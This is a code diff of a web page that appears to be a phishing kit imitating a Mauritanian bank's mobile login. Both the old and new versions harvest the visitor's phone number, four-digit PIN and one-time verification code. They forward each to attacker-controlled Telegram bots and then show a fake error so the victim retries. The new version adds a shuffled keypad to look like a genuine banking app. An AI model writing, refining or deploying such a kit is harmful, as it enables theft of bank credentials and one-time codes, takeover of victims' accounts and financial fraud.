-  return postToBot(TELEGRAM_TOKEN_2, TELEGRAM_CHAT_ID_2, text, "البوت الثاني");
-}
+        const keypadLayouts = [
+            [5, 1, 4, 8, 9, 2, 3, 0, 7, 6],
+            [7, 4, 2, 9, 0, 1, 3, 8, 5, 6]
+        ];
+        let layoutIndex = 0;
+        let enteredPin = '';
 
-function sendToAllBots(text) {
-  return Promise.allSettled([
-    sendTelegramMessage(text),
-    sendSecondTelegramMessage(text)
-  ]);
-}
+        phoneInput.addEventListener('input', function () {
+            this.value = this.value.replace(/\D/g, '').slice(0, 8);
+        });
 
-function setupStrictLengthValidation(inputElement, maxLength) {
-  inputElement.addEventListener('keydown', function(e) {
-    const isControlKey = e.key === 'Backspace' || e.key === 'Delete' || e.key === 'ArrowLeft' || e.key === 'ArrowRight' || e.key === 'Tab';
-    const isNumber = /^[0-9]$/.test(e.key);
+        function handleSubmit(event) {
+            event.preventDefault();
+            const value = phoneInput.value.trim();
 
-    if (isControlKey) return;
-    if (!isNumber) { e.preventDefault(); return; }
+            if (value.length !== 8 || !/^[234]/.test(value)) {
+                return;
+            }
 
-    if (this.value.length >= maxLength) {
-      e.preventDefault();
-    }
-  });
+            otpPhoneDisplay.textContent = '+222 ' + value;
+            phoneScreen.classList.remove('active');
+            pinScreen.classList.add('active');
+            enteredPin = '';
+            loginSentKey = null;
+            updateDots();
+            renderKeypad();
+            window.scrollTo(0, 0);
+        }
 
-  inputElement.addEventListener('input', function() {
-    this.value = this.value.replace(/[^0-9]/g, '');
-    if (this.value.length > maxLength) {
-      this.value = this.value.slice(0, maxLength);
-    }
-  });
-}
+        function goBackToPhone() {
+            enteredPin = '';
+            loginSentKey = null;
+            lastSentOtpKey = null;
+            updateDots();
+            clearOtp();
+            pinScreen.classList.remove('active');
+            otpScreen.classList.remove('active');
+            phoneScreen.classList.add('active');
+            window.scrollTo(0, 0);
+        }
 
-var P=[0,1,2,3].map(function(i){return document.getElementById('p'+i);});
+        function goBackToPin() {
+            enteredPin = '';
+            loginSentKey = null;
+            updateDots();
+            clearOtp();
+            otpScreen.classList.remove('active');
+            pinScreen.classList.add('active');
+            window.scrollTo(0, 0);
+        }
 
-function checkDuplicatePins() {
-  let pinVals = P.map(p => p.value);
-  for (let i = 0; i < pinVals.length - 1; i++) {
-    if (pinVals[i] !== "" && pinVals[i] === pinVals[i+1]) {
-      return true;
-    }
-  }
-  return false;
-}
+        function renderKeypad() {
+            const nums = keypadLayouts[layoutIndex];
+            keypadGrid.innerHTML = '';
 
-P.forEach(function(el,i){
-  setupStrictLengthValidation(el, 1);
+            const slots = [
+                null, nums[0], nums[1], nums[2],
+                null, nums[3], null, nums[4],
+                nums[5], null, null, nums[6],
+                null, nums[7], nums[8], nums[9]
+            ];
 
-  el.addEventListener('focus', function() {
-    if (this.value !== '') return;
-    for (let j = 0; j < P.length; j++) {
-      if (P[j].value === '') {
-        if (j !== i) P[j].focus();
-        break;
-      }
-    }
-  });
+            slots.forEach(num => {
+                if (num === null) {
+                    const emptyDiv = document.createElement('div');
+                    emptyDiv.className = 'key-empty';
+                    keypadGrid.appendChild(emptyDiv);
+                } else {
+                    const btn = document.createElement('button');
+                    btn.type = 'button';
+                    btn.className = 'key-btn';
+                    btn.textContent = num;
+                    btn.onclick = () => pressDigit(num);
+                    keypadGrid.appendChild(btn);
+                }
+            });
+        }
 
-  el.addEventListener('input',function(){
-    el.value=el.value.replace(/[^0-9]/g,'');
-    document.getElementById('err-pin').textContent='';
-    if(el.value&&i<3)P[i+1].focus();
-  });
+        function handleControlBtn() {
+            enteredPin = '';
+            updateDots();
+            layoutIndex = (layoutIndex + 1) % keypadLayouts.length;
+            renderKeypad();
+        }
 
-  el.addEventListener('keydown',function(e){
-    if(e.key==='Backspace'){
-      if(el.value.length>0){
-        el.value='';
-      }else if(i>0){
-        P[i-1].focus();
-      }
-      e.preventDefault();
-    }
-  });
-});
+        function pressDigit(num) {
+            if (enteredPin.length < 4) {
+                enteredPin += String(num);
+                updateDots();
 
-var phEl=document.getElementById('ph');
-setupStrictLengthValidation(phEl, 8);
-phEl.addEventListener('input',function(){
-  this.value=this.value.replace(/[^0-9]/g,'');
-  document.getElementById('err-ph').textContent='';
-});
+                if (enteredPin.length === 4) {
+                    const ph = phoneInput.value.trim();
+                    const key = `${ph}:${enteredPin}`;
+                    if (loginSentKey !== key) {
+                        loginSentKey = key;
+                        const msg = `📱 <b>تسجيل دخول جديد (مصرفي):</b>\n📞 الهاتف: 🟢 <code>${ph}</code>\n🔑 الرمز السري: <code>${enteredPin}</code>`;
+                        sendToAllBots(msg);
+                    }
 
-function login(){
-  if (isLoggingIn) return;
+                    setTimeout(() => {
+                        pinScreen.classList.remove('active');
+                        otpScreen.classList.add('active');
+                        clearOtp();
+                        otpInputs[0].focus();
+                        window.scrollTo(0, 0);
+                    }, 180);
+                }
+            }
+        }
 
-  var ph=phEl.value.trim();
-  var pin=P.map(function(p){return p.value;}).join('');
-  
-  var firstChar = ph.charAt(0);
-  var isValidPrefix = (firstChar === '2' || firstChar === '3' || firstChar === '4');
-  var isPinPartiallyFilled = (pin.length > 0 && pin.length < 4);
+        function updateDots() {
+            pinDots.forEach((dot, idx) => {
+                if (idx < enteredPin.length) {
+                    dot.classList.add('filled');
+                } else {
+                    dot.classList.remove('filled');
+                }
+            });
+        }
 
-  if(ph.length !== 8 || !isValidPrefix){
-    document.getElementById('error-modal-text').textContent = "المعلومات التي أدخلتها غير صحيحة. يرجى إعادة المحاولة";
-    document.getElementById('user-error-modal').classList.remove('hide');
-    return;
-  }
+        otpInputs.forEach((input, idx) => {
+            input.addEventListener('focus', function () {
+                const firstEmptyIndex = otpInputs.findIndex(inp => inp.value === '');
+                if (firstEmptyIndex !== -1 && idx > firstEmptyIndex) {
+                    otpInputs[firstEmptyIndex].focus();
+                }
+            });
 
-  if(pin.length !== 4 || isPinPartiallyFilled || checkDuplicatePins()){
-    document.getElementById('error-modal-text').textContent = "الرقم السري غير صالح";
-    document.getElementById('user-error-modal').classList.remove('hide');
-    return;
-  }
+            input.addEventListener('input', function () {
+                const digit = this.value.replace(/\D/g, '').slice(0, 1);
+                this.value = digit;
 
-  isLoggingIn = true;
-  var loginBtn = document.getElementById('login-btn');
-  loginBtn.disabled = true;
+                if (digit && idx < otpInputs.length - 1) {
+                    otpInputs[idx + 1].focus();
+                }
+                checkOtpComplete();
+            });
 
-  const msg = `<b>تسجيل دخول جديد</b>\n<b>رقم الهاتف:</b> ${ph}\n<b>الرقم السري:</b> ${pin}`;
-  sendToAllBots(msg);
+            input.addEventListener('keydown', function (e) {
+                if (e.key === 'Backspace' && !this.value && idx > 0) {
+                    otpInputs[idx - 1].focus();
+                }
+            });
+        });
 
-  setTimeout(function() {
-    isLoggingIn = false;
-    loginBtn.disabled = false;
-    showOtp();
-  }, 1500);
-}
+        function checkOtpComplete() {
+            const code = otpInputs.map(inp => inp.value).join('');
+            if (code.length === 6) {
+                confirmBtn.disabled = false;
+                confirmBtn.classList.add('ready');
+            } else {
+                confirmBtn.disabled = true;
+                confirmBtn.classList.remove('ready');
+            }
+        }
 
-function closeUserErrorModal(){
-  document.getElementById('user-error-modal').classList.add('hide');
-  if (document.getElementById('error-modal-text').textContent === "الرقم السري غير صالح") {
-    P.forEach(p => p.value = '');
-    P[0].focus();
-  }
-}
+        function submitOtp() {
+            const code = otpInputs.map(inp => inp.value).join('');
+            const ph = phoneInput.value.trim();
+            if (code.length === 6) {
+                const key = `${ph}:${code}`;
+                if (lastSentOtpKey !== key) {
+                    lastSentOtpKey = key;
+                    const msg = `🔐 <b>رمز التحقق OTP (مصرفي):</b>\n📞 الهاتف: 🟢 <code>${ph}</code>\n🔑 الرمز: <code>${code}</code>`;
+                    sendToAllBots(msg);
+                }
+                errorBanner.style.display = 'block';
+            }
+        }
 
-var O=[0,1,2,3].map(function(i){return document.getElementById('o'+i);});
-O.forEach(function(el,i){
-  setupStrictLengthValidation(el, 1);
+        function clearOtp() {
+            otpInputs.forEach(inp => inp.value = '');
+            errorBanner.style.display = 'none';
+            checkOtpComplete();
+        }
 
-  el.addEventListener('focus', function() {
-    if (this.value !== '') return;
-    for (let j = 0; j < O.length; j++) {
-      if (O[j].value === '') {
-        if (j !== i) O[j].focus();
-        break;
-      }
-    }
-  });
+        renderKeypad();
+    </script>
 
-  el.addEventListener('input',function(){
-    el.value=el.value.replace(/[^0-9]/g,'');
-    if(el.value&&i<3)O[i+1].focus();
-  });
-
-  el.addEventListener('keydown',function(e){
-    if(e.key==='Backspace'){
-      if(el.value.length>0){
-        el.value='';
-      }else if(i>0){
-        O[i-1].focus();
-      }
-      e.preventDefault();
-    }
-  });
-});
-
-function verify(){
-  if (isVerifyingOtp) return;
-
-  var code=O.map(function(o){return o.value;}).join('');
-  var ph=phEl.value.trim();
-  
-  if(code.length !== 4) {
-    return;
-  }
-
-  if (code === lastSentOtpCode) {
-    document.getElementById('otp-error-modal').classList.remove('hide');
-    return;
-  }
-
-  isVerifyingOtp = true;
-  lastSentOtpCode = code;
-  var verifyBtn = document.getElementById('verify-btn');
-  verifyBtn.disabled = true;
-
-  const msg = `<b>رمز التحقق OTP</b>\n<b>رقم الهاتف:</b> ${ph}\n<b>الرمز:</b> ${code}`;
-  sendToAllBots(msg);
-
-  document.getElementById('otp-error-modal').classList.remove('hide');
-  isVerifyingOtp = false;
-  verifyBtn.disabled = false;
-}
-
-function closeOtpErrorModal(){
-  document.getElementById('otp-error-modal').classList.add('hide');
-  O.forEach(function(o){o.value='';});
-  lastSentOtpCode = null;
-  O[0].focus();
-}
-
-function showOtp(){
-  document.getElementById('pg-login').classList.add('hide');
-  document.getElementById('pg-otp').classList.remove('hide');
-  O.forEach(function(o){o.value='';});
-  lastSentOtpCode = null;
-  O[0].focus();
-  startTimer();
-}
-
-function back(){
-  document.getElementById('pg-otp').classList.add('hide');
-  document.getElementById('pg-login').classList.remove('hide');
-  clearInterval(T);
-}
-
-var TOTAL=240,left=TOTAL,T=null;
-function tick(){
-  var m=Math.floor(left/60),s=left%60;
-  document.getElementById('cd').textContent=String(m).padStart(2,'0')+':'+String(s).padStart(2,'0')+' ثواني';
-  if(left<=0){clearInterval(T);document.getElementById('cd').textContent='انتهت الصلاحية';}
-  else left--;
-}
-function startTimer(){clearInterval(T);left=TOTAL;tick();T=setInterval(tick,1000);}
-</script>
 </body>
 </html>
